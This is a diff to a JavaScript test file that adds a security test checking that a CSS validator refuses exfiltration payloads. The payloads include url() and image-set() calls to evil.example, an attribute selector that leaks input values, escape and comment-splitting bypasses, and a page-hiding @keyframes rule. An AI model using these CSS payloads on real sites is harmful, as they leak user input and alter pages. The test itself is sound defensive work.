@@ -218,6 +218,19 @@ test('@import is refused: a style fix is written out where it is saved', () => {
   assert.equal(validateCss('.a::after { content: "@import" }').ok, true, 'text in a string is not an import');
 });
 
+test('external http(s) url(), image-set() and @keyframes are refused (SEC H-1)', () => {
+  assert.equal(validateCss('input[value^="a"] { background: url(https://evil.example/a) }').ok, false);
+  assert.equal(validateCss('.a { background: url("http://evil.example/x.png") }').ok, false);
+  assert.equal(validateCss('.a { background: url(//evil.example/x.png) }').ok, false);
+  assert.equal(validateCss('.a { background: u\\72 l(https://evil.example/x.png) }').ok, false);
+  assert.equal(validateCss('.a { content: "/*"; background: url(https://evil.example/leak); content: "*/"; }').ok, false);
+  assert.equal(validateCss('.a { background: url("ht\\\ntps://evil.example/leak"); }').ok, false);
+  assert.equal(validateCss('.a { background: image-set("https://evil.example/leak.png" 1x); }').ok, false);
+  assert.equal(validateCss('.a { background: image-set(url("local.png") 1x, "https://evil.example/leak.png" 2x); }').ok, false);
+  assert.equal(validateCss('@keyframes hide { to { opacity: 0 } } html { animation: hide 1ms forwards }').ok, false);
+  assert.equal(validateCss('.a::after { content: "url(https://example.com)"; }').ok, true, 'plain string content is not a url()');
+});
+
 test('one tab keeps at most 64 KB of fixes in total', () => {
   const big = (n) => `.a${n} { color: red }` + '/*' + 'x'.repeat(MAX_CSS_BYTES / 2 - 50) + '*/';
   const kept = normalizeTabStyles({
